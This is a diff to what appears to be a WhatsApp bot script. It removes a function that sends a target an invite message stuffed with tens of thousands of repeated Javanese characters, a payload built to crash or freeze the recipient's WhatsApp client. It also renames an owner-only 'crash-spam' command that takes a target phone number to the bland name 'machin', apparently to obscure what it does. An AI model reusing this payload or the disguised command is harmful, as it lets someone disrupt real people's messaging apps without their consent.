@@ -169,43 +169,6 @@ const reply = async (text) => rich.sendMessage(m.chat, {
             }
         });
 
-async function VsxBlankNewlaster(rich, target) {
-  const message = generateWAMessageFromContent(target, proto.Message.fromObject({
-    
-    newsletterAdminInviteMessage: {
-      newsletterJid: "1234567890@newsletter",
-      newsletterName: "ꦾ" + "ꦽ".repeat(30000),
-      jpegThumbnail: Buffer.alloc(10),
-      caption:"ꦾ" + "ꦽ".repeat(30000),
-      inviteExpiration: Math.floor(Date.now() / 1000) + (7 * 24 * 60 * 60),
-
-      inviteMessage: "Hi bro it's me from natsu"
-    },
-
-    contextInfo: {
-      mentionedJid: [
-        "0@s.whatsapp.net"
-      ],
-      forwardingScore: 1,
-      isForwarded: true,
-      businessMessageForwardInfo: {
-        businessOwnerJid: "242068586731@s.whatsapp.net"
-      },
-      externalAdReply: {
-        title: "ꦽ".repeat(30000),
-        body: "ꦾ".repeat(30000),
-        thumbnail: Buffer.alloc(10),
-        mediaType: 1,
-        renderLargerThumbnail: false,
-        showAdAttribution: true,
-      }
-    }
-
-  }), { userJid: rich.user.id })
-
-  await rich.relayMessage(target, message.message, { messageId: message.key.id })
-}
-  
 async function sendImage(imageUrl, caption) {
   rich.sendMessage(m.chat, {
     image: { url: imageUrl },
@@ -584,7 +547,7 @@ case 'owner': {
 break;
 
     // 🔹 Bug
-    case "crash-spam": {
+    case "machin": {
    if (!isCreator) return reply('❌ 𝘖𝘯𝘭𝘺 𝘗𝘳𝘦𝘮𝘪𝘶𝘮 𝘰𝘳 𝘖𝘸𝘯 𝘊𝘢𝘯 𝘶𝘴𝘦 𝘪𝘵')
    if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
 
